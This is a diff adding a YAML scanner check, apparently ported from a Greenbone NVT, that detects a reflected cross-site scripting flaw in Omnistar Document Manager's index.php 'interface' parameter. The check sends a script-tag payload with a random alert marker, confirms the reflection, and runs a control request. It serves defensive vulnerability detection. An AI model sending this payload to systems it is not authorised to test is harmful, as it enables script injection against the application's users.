@@ -1,0 +1,119 @@
+# Omnistar Document Manager <= 8.0 index.php interface parameter reflected XSS (no CVE)
+#
+# index.php prints the interface parameter into the page without encoding it, so
+# interface="><script>alert('<marker>')</script> puts the script into the reply.
+#
+# Detection (QoD 75): index.php must show ">Document Management Software<", and the request of the NVT with a random
+# marker in the alert must return the injected script unescaped and the ">Interface Name:<" label with HTTP 200.
+# Control: the same payload on a script that is not index.php must not be reflected, so servers that echo every URL
+# are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_omnistar_dms_mult_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# random marker instead of document.cookie and echo-everything control. The NVT title lists several flaws; only the
+# XSS it tests is covered.
+uid: 09406dce-9dad-4675-a6eb-1c863cc93d5a
+name: "Omnistar Document Manager index.php interface reflected cross-site scripting"
+description: |
+  Omnistar Document Manager 8.0 and earlier prints the interface parameter of index.php into its page without
+  encoding it, which lets an attacker run script in the browser of a user who follows a crafted link.
+
+  This check opens index.php under /dm, /dms and the web root to recognise the product (page text "Document
+  Management Software"), then requests index.php with interface set to a script element carrying a random marker. It
+  reports the application when that script comes back unescaped. The same payload on another script name must not be
+  reflected, so servers that echo every URL are not reported.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [omnistar, document-manager, xss, reflected, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "noctis" + rand_hex(6);
+      #{ tok: t, inj: "\"><script>alert('" + t + "')</script>", ctl: "noctis" + rand_hex(4) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/dm", "/dms", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "page.status == 200 && stridx(page.body, \">Document Management Software<\") >= 0"
+    send: "GET {{dir}}/index.php?interface={{g.inj}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.banner) == "string" { r.banner } else { "" };
+      let pb = if type_of(page.body) == "string" { page.body } else { "" };
+      let cal = page.status == 200 && stridx(pb, ">Document Management Software<") >= 0;
+      #{ ok: cal && r.connected && ereg("^HTTP/1\\.[01] 200", b) && stridx(b, g.inj) >= 0 && stridx(b, ">Interface Name:<") >= 0 }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/{{g.ctl}}.php?interface={{g.inj}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && stridx(b, g.inj) < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Omnistar Document Manager index.php interface reflected cross-site scripting"
+        description: "A script element sent in the interface parameter of the Omnistar Document Manager index.php came back unescaped in the reply, while the same payload on another script name was not reflected."
+        remediation: "Upgrade Omnistar Document Manager to a release that encodes the interface parameter, or replace it, and restrict access to the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/index.php?interface= with a script element carrying a random marker returned the script unescaped"
+      stop: true
